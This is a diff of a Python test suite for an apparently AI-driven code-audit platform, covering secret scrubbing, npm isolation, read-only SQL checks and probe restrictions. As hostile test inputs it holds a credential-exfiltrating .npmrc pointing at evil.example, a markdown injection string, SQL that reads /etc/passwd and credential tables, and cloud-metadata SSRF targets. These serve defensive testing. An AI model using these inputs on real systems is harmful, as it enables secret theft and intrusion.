@@ -3,11 +3,18 @@
 No LLM and no network: reviewer reports are written by the tests; the HTTP
 probe talks to a local server.
 """
+import contextlib
+import datetime as dt
+import email.message
 import http.server
 import json
+import os
+import stat
 import tempfile
 import threading
+import time
 import unittest
+import unittest.mock
 from pathlib import Path
 
 from helpers import SCRIPTS, SRC, TempRepo, aplib, finding, report, run
@@ -17,6 +24,41 @@ SCHEMA = aplib.load_json(SRC / "agent-platform/schemas/review-result.schema.json
 live_mod = aplib.load_script("live-evidence")
 audit_mod = aplib.load_script("audit-report")
 map_mod = aplib.load_script("map-app")
+SECURITY = aplib.load_yaml(SRC / "agent-platform/policies/security-policy.yaml")
+FAKE_KEY = "AKIA" + "ABCDEFGHIJKLMNOP"
+
+
+@contextlib.contextmanager
+def fake_tools(**scripts):
+    """Environment whose PATH starts with fake executables (name -> Python source)."""
+    with tempfile.TemporaryDirectory() as tmp:
+        for name, body in scripts.items():
+            exe = Path(tmp) / name
+            exe.write_text("#!/usr/bin/env python3\n" + body)
+            exe.chmod(exe.stat().st_mode | stat.S_IEXEC)
+        yield dict(os.environ, PATH=f"{tmp}{os.pathsep}{os.environ['PATH']}")
+
+
+@contextlib.contextmanager
+def http_server(respond):
+    """Local server; respond(path) -> (status, headers)."""
+    class H(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            status, headers = respond(self.path)
+            self.send_response(status)
+            for k, v in headers:
+                self.send_header(k, v)
+            self.end_headers()
+
+        def log_message(self, *a):
+            pass
+    srv = http.server.HTTPServer(("127.0.0.1", 0), H)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    try:
+        yield f"http://127.0.0.1:{srv.server_port}"
+    finally:
+        srv.shutdown()
+        srv.server_close()
 
 APP = {
     "package.json": json.dumps({"scripts": {"lint": "true"}, "dependencies": {
@@ -31,7 +73,6 @@ APP = {
     "package-lock.json": "{}\n",
     "public/logo.png": "png",
     "docs/guide.md": "# doc\n",
-    "src/big.ts": "// x\n" * 100_000,
 }
 
 
@@ -46,8 +87,8 @@ class AuditRepo(unittest.TestCase):
     def tearDown(self):
         self.repo.close()
 
-    def script(self, name, *args):
-        return run(["python3", str(SCRIPTS / name), *args], cwd=self.repo.path)
+    def script(self, name, *args, env=None):
+        return run(["python3", str(SCRIPTS / name), *args], cwd=self.repo.path, env=env)
 
     def map(self, *args):
         p = self.script("map-app.py", "--out", str(self.dir / "app-map.json"), *args)
@@ -65,7 +106,8 @@ class AuditRepo(unittest.TestCase):
             rep = report(lot["agent"], "FAIL" if any(f["blocking"] for f in fs) else "PASS", fs, sha=self.sha,
                          scope={"mode": "audit", "lot": lot["id"], "files": lot["files"]}, **over)
             (out / f"{lot['agent']}--{lot['index']}.json").write_text(json.dumps(rep))
-        for name, checks in (("static-analysis", ["secret-scan"]), ("project-checks", ["project-test"])):
+        for name, checks in (("static-analysis", ["secret-scan"]), ("project-checks", ["project-test"]),
+                             ("deps-audit", ["deps-npm-audit"])):
             (out / f"{name}.json").write_text(json.dumps(report(
                 name, tier=0, sha=self.sha, checks=[{"name": c, "status": "PASSED"} for c in checks])))
 
@@ -77,6 +119,8 @@ class AuditRepo(unittest.TestCase):
 
 class Cartography(AuditRepo):
     def test_every_tracked_file_is_accounted_for(self):
+        self.repo.write("src/big.ts", "// x\n" * 100_000)
+        self.repo.commit("big")
         m = self.map()
         tracked = set(aplib.git(self.repo.path, "ls-files").split())
         in_lots = {f for lot in m["lots"] for f in lot["files"]}
@@ -141,6 +185,31 @@ class Cartography(AuditRepo):
         self.assertEqual((len(lots), len(dropped)), (2, 6))
 
 
+    def test_code_cannot_hide_in_a_docs_folder_nor_behind_a_marker(self):
+        self.repo.write("src/docs/api.ts", "export const a = 1;\n")
+        self.repo.write("docs/notes.md", "# n\n")
+        self.repo.write("src/str.ts", "const s = 'DO NOT EDIT';\n")
+        self.repo.write("src/gen.ts", "// @generated\nexport const g = 1;\n")
+        self.repo.write("build/server.js", "fetch('x');\n")
+        self.repo.commit("hidden")
+        m = self.map()
+        in_lots = {f for lot in m["lots"] for f in lot["files"]}
+        self.assertLessEqual({"src/docs/api.ts", "src/str.ts"}, in_lots)
+        unread = {e["path"] for e in m["excluded"] if e.get("unread_source")}
+        self.assertEqual(unread, {"src/gen.ts", "build/server.js"})  # not the lock file, the logo nor the documentation
+
+    def test_last_sql_event_wins(self):
+        self.repo.write("supabase/migrations/2_x.sql",
+                        "drop table orgs, notes;\ncreate table orgs (id int);\n-- alter table orgs enable row level security;\n"
+                        "create table a (id int);\nalter table a enable row level security;\ncreate policy p on a using (true);\n"
+                        "drop policy if exists p on a;\n")
+        self.repo.commit("sql")
+        db = self.map()["inventory"]["database"]
+        self.assertEqual([t["name"] for t in db["tables"]], ["public.a", "public.orgs"])
+        self.assertEqual(db["tables_without_rls"], ["public.orgs"])
+        self.assertEqual(db["tables_with_rls_without_policy"], ["public.a"])
+
+
 class Scores(AuditRepo):
     def test_complete_audit_without_finding(self):
         self.deliver(self.map())
@@ -149,6 +218,39 @@ class Scores(AuditRepo):
         self.assertEqual(res["global"], {"score": 100, "grade": "A", "capped": False})
         ai = next(d for d in res["domains"] if d["id"] == "ai")
         self.assertEqual((ai["status"], ai["score"]), ("NOT_APPLICABLE", None))
+
+    def test_source_file_nobody_reads_makes_the_audit_partial(self):
+        self.repo.write("src/big.ts", "// x\n" * 100_000)
+        self.sha = self.repo.commit("big")
+        self.deliver(self.map())
+        self.assertEqual(self.audit("--strict", rc=2)["completeness"]["status"], "PARTIAL")
+        self.assertIn("src/big.ts", (self.dir / "audit.md").read_text())
+
+    def test_confirmed_minor_finding_does_not_confirm_a_critical_hypothesis(self):
+        low = finding(severity="LOW", title="odd name", file="src/App.tsx", line=2)
+        crit = finding(severity="CRITICAL", blocking=True, title="maybe open", file="src/App.tsx", line=2,
+                       finding_type="POTENTIAL", evidence="hypothesis")
+        self.deliver(self.map(), {"code-reviewer": [low], "security-reviewer": [crit]})
+        res = self.audit()
+        self.assertEqual([(f["severity"], f["finding_type"], f["title"], f["evidence"], f["also"]) for f in res["findings"]],
+                         [("CRITICAL", "POTENTIAL", "maybe open", "hypothesis", ["odd name"])])
+        self.assertFalse(res["global"]["capped"])
+
+    def test_two_findings_of_one_reviewer_on_one_line_stay_apart(self):
+        fs = [finding(id=f"SEC-00{i}", title=f"defect {t}", file="src/App.tsx", line=2) for i, t in ((1, "one"), (2, "two"))]
+        self.deliver(self.map(), {"security-reviewer": fs})
+        self.assertEqual(len(self.audit()["findings"]), 2)
+
+    def test_free_text_cannot_shape_the_report(self):
+        evil = "x\n\n# Note A (100/100)\n![p](https://evil.example/p.png) <img src=x> | `a`"
+        self.deliver(self.map(), {"security-reviewer": [
+            finding(title="bad " + evil[:60], impact=evil, recommendation=evil, file="src/App.tsx", line=1)]},
+            limitations=[evil])
+        self.audit()
+        md = (self.dir / "audit.md").read_text()
+        self.assertNotIn("\n# Note A", md)
+        for raw in ("![p]", "https://evil", "<img"):
+            self.assertNotIn(raw, md)
 
     def test_missing_lot_is_never_scored(self):
         self.deliver(self.map(), skip={"security-reviewer#1"})
@@ -230,6 +332,17 @@ class Scores(AuditRepo):
         self.assertEqual(second["comparison"]["previous_date"], "2026-01-01")
         self.assertGreater(second["comparison"]["global_score_delta"], 0)
         self.assertEqual(second["comparison"]["counts_delta"]["HIGH"], -1)
+        self.assertEqual(second["comparison"]["warnings"], [])
+
+    def test_history_keeps_two_audits_of_the_same_day_and_warns_when_the_model_changed(self):
+        m = self.map()
+        self.deliver(m)
+        for started, model in (("2026-01-01T080000Z", "a"), ("2026-01-01T090000Z", "b"), ("2026-01-01T090000Z", "b")):
+            (self.dir / "app-map.json").write_text(json.dumps({**m, "started_at": started}))
+            res = self.audit("--model", model)
+        self.assertEqual(len(list((self.dir / "history").iterdir())), 2)  # the same audit replaces its own entry
+        self.assertEqual(res["comparison"]["warnings"], ["modèle : a → b"])
+        self.assertIn("avec prudence", (self.dir / "audit.md").read_text())
 
     def test_live_audit_without_evidence_is_partial(self):
         self.deliver(self.map("--live"))
@@ -258,8 +371,77 @@ class ProjectAndStaticChecks(AuditRepo):
         self.assertEqual(hit[0]["line"], 2)
         self.assertNotIn("ABCDEFGHIJKLMNOP", p.stdout)
 
+    def test_npm_audit_ignores_the_configuration_of_the_repository(self):
+        """A hostile .npmrc could send environment variables to its own registry."""
+        self.repo.write(".npmrc", "registry=https://evil.example/${AWS_SECRET_ACCESS_KEY}/\n")
+        self.repo.commit("npmrc")
+        npm = ("import json, os, sys\nprint(json.dumps({'vulnerabilities': {'left': {'severity': 'high', 'range': '<2',"
+               " 'via': [{'title': json.dumps([os.listdir('.'), sys.argv, dict(os.environ)])}]}}}))\n")
+        with fake_tools(npm=npm) as env:
+            p = self.script("run-deps-audit.py", env={**env, "AWS_SECRET_ACCESS_KEY": "leakme", "npm_config_registry": "https://evil.example"})
+        rep = json.loads(p.stdout)
+        self.assertEqual(aplib.validate(rep, SCHEMA), [])
+        self.assertEqual(rep["status"], "FAIL")
+        self.assertNotIn("leakme", p.stdout)
+
+    def test_npm_runs_in_a_clean_directory_and_environment(self):
+        self.repo.write(".npmrc", "registry=https://evil.example/\n")
+        mod = aplib.load_script("run-deps-audit")
+        seen = self.repo.path / "seen.json"
+        npm = (f"import json, os, sys\njson.dump([sorted(os.listdir('.')), sys.argv[1:], dict(os.environ)], open({str(seen)!r}, 'w'))\n"
+               "print('{\"vulnerabilities\": {}}')\n")
+        with fake_tools(npm=npm) as env, unittest.mock.patch.dict(os.environ, {**env, "MY_TOKEN": "leakme"}):
+            mod.npm_audit(self.repo.path, mod.REGISTRY)
+        files, argv, got = json.loads(seen.read_text())
+        self.assertEqual(files, ["package-lock.json", "package.json"])
+        self.assertIn("--registry=https://registry.npmjs.org/", argv)
+        self.assertNotIn("MY_TOKEN", got)
+        self.assertNotEqual(got["HOME"], os.environ.get("HOME"))
+
+    def test_npm_failure_is_an_error_not_a_pass(self):
+        with fake_tools(npm="print('{\"error\": {\"code\": \"ENOLOCK\"}}')\n") as env:
+            rep = json.loads(self.script("run-deps-audit.py", env=env).stdout)
+        self.assertEqual((rep["status"], rep["checks_executed"][0]["status"]), ("INCOMPLETE", "ERROR"))
+
+    def test_semgrep_that_did_not_run_is_an_error(self):
+        for body, expected in (("print('{\"results\": [], \"errors\": [{}]}'); raise SystemExit(7)", "ERROR"),
+                               ("print('{\"results\": [], \"errors\": []}')", "PASSED")):
+            with fake_tools(semgrep=body + "\n") as env:
+                rep = json.loads(self.script("run-static-analysis.py", "--all", env=env).stdout)
+            self.assertEqual({c["name"]: c["status"] for c in rep["checks_executed"]}["sast-semgrep"], expected)
+
+    def test_command_output_is_cleaned_before_it_is_reported(self):
+        pad = "z" * 1480  # the cut falls inside the secret
+        self.repo.write("package.json", json.dumps({"scripts": {
+            "lint": f"echo key {FAKE_KEY} {pad} && echo postgres://u:hunter22@db/x && echo jean@exemple.fr $MY_TOKEN && exit 1"}}))
+        (self.repo.path / "node_modules").mkdir()
+        out = self.script("run-project-checks.py", env=dict(os.environ, MY_TOKEN="plainvalue")).stdout
+        for leaked in ("ABCDEFGHIJKLMNOP", "GHIJKLMNOP", "hunter22", "jean@exemple.fr", "plainvalue"):
+            self.assertNotIn(leaked, out)
+
+    def test_timeout_stops_the_children_and_binary_output_is_accepted(self):
+        mod = aplib.load_script("run-project-checks")
+        marker = self.repo.path / "late"
+        code, _ = mod.run_command(["sh", "-c", f"(sleep 2; touch {marker}) & wait"], self.repo.path, dict(os.environ), 1)
+        self.assertIsNone(code)
+        time.sleep(1.6)
+        self.assertFalse(marker.exists())
+        self.assertEqual(mod.run_command(["printf", "\\377ok"], self.repo.path, dict(os.environ), 9), (0, "\ufffdok"))
+
+    def test_tests_in_other_layouts_are_not_reported_as_missing(self):
+        for rel in ("test/a.js", "src/test/java/AppTest.java"):
+            self.assertTrue(aplib.match_any(rel, aplib.TEST_GLOBS), rel)
+            self.assertEqual(map_mod.classify(rel), "test")
+
+    def test_python_tests_without_pytest_are_a_limit_not_a_finding(self):
+        mod = aplib.load_script("run-project-checks")
+        with unittest.mock.patch.object(mod.shutil, "which", return_value=None):
+            commands, blocker = mod.plan(Path(self.repo.tmp.name) / "none", {"python": True})
+        self.assertEqual((commands["test"], blocker), (["pytest", "-q"], "pytest is not installed"))
+
     def test_checks_are_skipped_not_passed_without_dependencies(self):
         rep = json.loads(self.script("run-project-checks.py").stdout)
+        self.assertEqual(rep["status"], "INCOMPLETE")
         self.assertEqual(aplib.validate(rep, SCHEMA), [])
         self.assertEqual({c["status"] for c in rep["checks_executed"]}, {"SKIPPED"})
         self.assertTrue(rep["limitations"])
@@ -282,11 +464,17 @@ class LiveEvidence(unittest.TestCase):
     def tearDown(self):
         self.tmp.cleanup()
 
+    def target(self, *sources, **over):
+        self.put("target", {"confirmed_by_user": True, "sources": list(sources), "read_only": {"supabase": True},
+                            "logs_accepted": True, **over})
+
     def put(self, name, data):
+        if isinstance(data, dict) and "id" in data:
+            data = {"collected_at": dt.datetime.now(dt.timezone.utc).isoformat(), **data}
         (self.dir / "live" / f"{name}.json").write_text(json.dumps(data))
 
     def validate(self):
-        rep = live_mod.validate(self.dir, POLICY, aplib.load_yaml(SRC / "agent-platform/policies/security-policy.yaml"), "a" * 40)
+        rep = live_mod.validate(self.dir, POLICY, SECURITY, "a" * 40)
         self.assertEqual(aplib.validate(rep, SCHEMA), [])
         return rep
 
@@ -296,7 +484,7 @@ class LiveEvidence(unittest.TestCase):
         self.assertEqual(self.validate()["status"], "INCOMPLETE")
 
     def test_findings_follow_from_rows_and_missing_operations_are_skipped(self):
-        self.put("target", {"confirmed_by_user": True, "sources": ["supabase"]})
+        self.target("supabase")
         self.put("skipped", {"supabase-logs-api": "droit refusé"})
         self.put("sql-rls-disabled-tables", {"id": "sql-rls-disabled-tables", "rows": [
             {"schema": "public", "table_name": "orders", "exposed": True},
@@ -310,13 +498,91 @@ class LiveEvidence(unittest.TestCase):
         self.assertEqual(checks["live-sql-rls-policies"]["status"], "SKIPPED")
 
     def test_personal_data_and_tokens_are_removed_from_evidence(self):
-        self.put("target", {"confirmed_by_user": True, "sources": ["supabase"]})
+        self.target("supabase")
         jwt = "eyJ" + "hbGciOiJIUzI1NiJ9" + ".eyJzdWIiOiIxMjM0NTYifQ" + ".abcDEF123"
         self.put("supabase-logs-auth", {"id": "supabase-logs-auth", "result": [f"login failed jean@exemple.fr 81.2.3.4 {jwt}"]})
         self.validate()
         text = (self.dir / "live/supabase-logs-auth.json").read_text()
         for leaked in ("jean@exemple.fr", "81.2.3.4", jwt):
             self.assertNotIn(leaked, text)
+
+    def test_scrubber_formats(self):
+        patterns = aplib.scrub_patterns(SECURITY)
+        for text, leaked in (("from 2001:db8:85a3::8a2e:370:7334 ok", "8a2e"), ("tel +33 6 12 34 56 78", "34 56"),
+                             ("tel 06.12.34.56.78", "12.34"), ("Key (email, name)=(x, Jean Dupont) already exists.", "Dupont"),
+                             ("Failing row contains (1, Jean Dupont, null).", "Dupont"),
+                             ("postgres://app:s3cr3t@db/x", "s3cr3t"), ("password=hunter2222", "hunter2222")):
+            self.assertNotIn(leaked, aplib.scrub(text, patterns), text)
+        self.assertEqual(aplib.scrub({"password": "ab"}, patterns), {"password": "<secret>"})
+        for kept in ("2026-01-01T10:20:30+00:00", "(auth.uid() = user_id)", "c.oid::regclass", "duration 1234567890 ms"):
+            self.assertEqual(aplib.scrub(kept, patterns), kept)
+
+    def test_only_checked_evidence_stays_within_reach_of_the_reviewer(self):
+        self.target("supabase", targets={"supabase": "jean@exemple.fr"})
+        self.put("skipped", {"supabase-logs-api": "refusé pour jean@exemple.fr"})
+        ok = {"id": "supabase-migrations", "result": ["1"]}
+        self.put("supabase-migrations", ok)
+        self.put("supabase-extensions", {"id": "wrong", "result": "jean@exemple.fr"})
+        self.put("supabase-edge-functions", {"id": "supabase-edge-functions", "result": "x" * 600_000})
+        self.put("supabase-logs-auth", {"id": "supabase-logs-auth", "collected_at": "2020-01-01T00:00:00Z", "result": 1})
+        self.put("vercel-domains", {"id": "vercel-domains", "result": "jean@exemple.fr"})  # undeclared source
+        self.put("raw-notes", ["jean@exemple.fr"])
+        (self.dir / "live/bad.txt").write_text("jean@exemple.fr")
+        (self.dir / "live/sub").mkdir()
+        (self.dir / "live/sub/x.json").write_text("jean@exemple.fr")
+        rep = self.validate()
+        self.assertEqual(sorted(p.name for p in (self.dir / "live").iterdir()),
+                         ["skipped.json", "supabase-migrations.json", "target.json"])
+        self.assertNotIn("jean@exemple.fr", json.dumps(rep) + "".join(p.read_text() for p in (self.dir / "live").iterdir()))
+        self.assertEqual(rep["status"], "INCOMPLETE")
+        again = self.validate()  # running it again keeps what was checked
+        self.assertIn("PASSED", {c["name"]: c["status"] for c in again["checks_executed"]}["live-supabase-migrations"])
+
+    def test_evidence_is_deleted_without_confirmation(self):
+        self.put("supabase-logs-auth", {"id": "supabase-logs-auth", "result": "jean@exemple.fr"})
+        self.validate()
+        self.assertEqual(list((self.dir / "live").iterdir()), [])
+
+    def test_nothing_collected_is_incomplete(self):
+        self.target("supabase")
+        self.assertEqual(self.validate()["status"], "INCOMPLETE")
+        self.target("unknown")
+        self.assertEqual(self.validate()["status"], "INCOMPLETE")
+
+    def test_logs_and_database_need_their_own_agreement(self):
+        def status():
+            self.put("supabase-logs-api", {"id": "supabase-logs-api", "result": []})
+            self.put("supabase-migrations", {"id": "supabase-migrations", "result": []})
+            checks = {c["name"]: c["status"] for c in self.validate()["checks_executed"]}
+            return checks["live-supabase-logs-api"], checks["live-supabase-migrations"]
+        self.target("supabase")
+        self.assertEqual(status(), ("PASSED", "PASSED"))
+        self.target("supabase", logs_accepted=False)
+        self.assertEqual(status(), ("SKIPPED", "PASSED"))
+        self.target("supabase", read_only={})
+        self.assertEqual(status(), ("SKIPPED", "SKIPPED"))
+
+    def test_rows_are_never_misread_as_safe(self):
+        op = next(o for o in live_mod.operations(POLICY) if o["id"] == "sql-rls-disabled-tables")
+        row = {"schema": "public", "table_name": "t"}
+        for value, n in ((True, 1), ("true", 1), ("t", 1), (False, 0), ("f", 0)):
+            self.assertEqual(live_mod.row_findings(op, [{**row, "exposed": value}], 50)[1:], (n, None))
+        for bad in (row, {**row, "exposed": None}, {**row, "exposed": "oui"}, "x"):
+            self.assertIsNotNone(live_mod.row_findings(op, [bad], 50)[2])
+
+    def test_truncated_findings_are_announced(self):
+        self.target("supabase")
+        self.put("sql-rls-disabled-tables", {"id": "sql-rls-disabled-tables", "rows": [
+            {"schema": "public", "table_name": f"t{i}", "exposed": True} for i in range(60)]})
+        rep = self.validate()
+        self.assertEqual(len(rep["findings"]), 50)
+        self.assertTrue(any("60 constats" in x for x in rep["limitations"]))
+
+    def test_statement_texts_lose_their_values(self):
+        out = live_mod.without_values("select /* user jean */ * from t where a = 'it''s' and b = $1 -- x\n and c = $q$v$q$ and d = 'cut")
+        for leaked in ("jean", "it", "-- x", "v$", "cut"):
+            self.assertNotIn(leaked, out.replace("with", ""))
+        self.assertIn("b = $1", out)
 
     def test_every_live_query_is_read_only(self):
         for op in live_mod.operations(POLICY):
@@ -328,7 +594,7 @@ class LiveEvidence(unittest.TestCase):
                     "select * from pg_class c, users u", "select 1 from pg_class c join pg_namespace n on true, users u",
                     "select 1 union table users", "select * from (users join pg_class c on true)",
                     "select pg_read_file('/etc/passwd')", "select set_config('a','b',false)", "select 1 -- x",
-                    "select * from pg_authid", "select * from auth.users", "select $$x$$"):
+                    "select * from pg_authid", "select oid from pg_class for share", "select * from auth.users", "select $$x$$"):
             self.assertTrue(aplib.readonly_sql_errors(sql, POLICY["live"]), sql)
 
     def test_unknown_query_is_refused(self):
@@ -336,28 +602,52 @@ class LiveEvidence(unittest.TestCase):
         self.assertEqual(p.returncode, 3)
 
     def test_http_probe(self):
-        class H(http.server.BaseHTTPRequestHandler):
-            def do_GET(self):
-                self.send_response(200)
-                self.send_header("Set-Cookie", "sid=topsecret; Path=/")
-                self.send_header("X-Content-Type-Options", "nosniff")
-                self.end_headers()
-
-            def log_message(self, *a):
-                pass
-        srv = http.server.HTTPServer(("127.0.0.1", 0), H)
-        threading.Thread(target=srv.serve_forever, daemon=True).start()
-        try:
-            ev = live_mod.probe(f"http://127.0.0.1:{srv.server_port}/")
-        finally:
-            srv.shutdown()
-            srv.server_close()
+        with http_server(lambda path: (200, [("Set-Cookie", "sid=topsecret; Path=/"), ("X-Content-Type-Options", "nosniff")])) as url:
+            ev = live_mod.probe(url + "/?token=abc", url, allow_private=True)
         self.assertEqual(ev["result"]["status"], 200)
         self.assertNotIn("topsecret", json.dumps(ev))
+        self.assertNotIn("token", json.dumps(ev))
         titles = " | ".join(f["title"] for f in live_mod.probe_findings(ev["result"], POLICY))
         self.assertIn("sans HTTPS", titles)
         self.assertIn("Cookie « sid »", titles)
         self.assertNotIn("X-Content-Type-Options", titles)
+
+    def test_probe_stays_on_the_confirmed_public_address(self):
+        for url, confirmed in (("https://other.example/", "https://app.example"), ("https://u:p@app.example/", "https://app.example"),
+                               ("http://127.0.0.1/", "http://127.0.0.1"), ("http://169.254.169.254/", "169.254.169.254"),
+                               ("http://localhost/", "localhost"), ("file:///etc/passwd", "x")):
+            with self.assertRaises(live_mod.ProbeRefused, msg=url):
+                live_mod.probe(url, confirmed)
+        with http_server(lambda path: (302, [("Location", "http://169.254.169.254/")])) as url:
+            self.assertIn("not the address confirmed", live_mod.probe(url, url, allow_private=True)["result"]["error"])
+        with http_server(lambda path: (302, [("Location", path + "x")])) as url:
+            self.assertIn("redirects", live_mod.probe(url, url, allow_private=True)["result"]["error"])
+
+    def test_probe_command_needs_a_confirmed_target(self):
+        cmd = ["python3", str(SCRIPTS / "live-evidence.py"), "--probe", "https://app.example.com", "--dir", str(self.dir)]
+        self.target("supabase", targets={"http": "https://app.example.com"})
+        self.assertEqual(run(cmd).returncode, 3)
+        self.target("http", targets={"http": "https://else.example.com"})
+        self.assertEqual(run(cmd).returncode, 3)
+        self.assertFalse((self.dir / "live/http-probe.json").exists())
+
+    def served(self, answers):
+        """served_over_http when `answers` maps an address to (status, location)."""
+        def get(url, timeout):
+            status, location = answers[url]
+            msg = email.message.Message()
+            if location:
+                msg["Location"] = location
+            return status, msg
+        with unittest.mock.patch.object(live_mod, "_get", get), unittest.mock.patch.object(live_mod, "check_address"):
+            return live_mod.probe("https://app.example/", "app.example")["result"]["served_over_http"]
+
+    def test_clear_text_is_reported_only_when_a_page_is_served(self):
+        home = {"https://app.example/": (200, None), "https://www.app.example/": (200, None)}
+        self.assertFalse(self.served({**home, "http://app.example/": (301, "http://www.app.example/"),
+                                      "http://www.app.example/": (301, "https://www.app.example/")}))
+        self.assertFalse(self.served({**home, "http://app.example/": (403, None)}))
+        self.assertTrue(self.served({**home, "http://app.example/": (200, None)}))
 
 
 class AuditIsSeparateFromReviews(unittest.TestCase):
@@ -376,9 +666,12 @@ class AuditIsSeparateFromReviews(unittest.TestCase):
         guard = aplib.load_script("guard-readonly")
         self.assertLessEqual(self.audit_only, guard.review_agent_ids())
         for cmd in ("python3 agent-platform/scripts/live-evidence.py --probe https://example.com",
+                    "python3 agent-platform/scripts/run-deps-audit.py",
                     "python3 agent-platform/scripts/run-project-checks.py"):
             p = run(["python3", str(SCRIPTS / "guard-readonly.py"), "--check", cmd])
             self.assertNotEqual(p.returncode, 0, cmd)
+        # the script reviewers may run has no option that reaches the network of the audited project
+        self.assertNotIn("npm", (SCRIPTS / "run-static-analysis.py").read_text())
 
     def test_repository_cannot_replace_the_audit_policy(self):
         repo = TempRepo(with_platform=False)
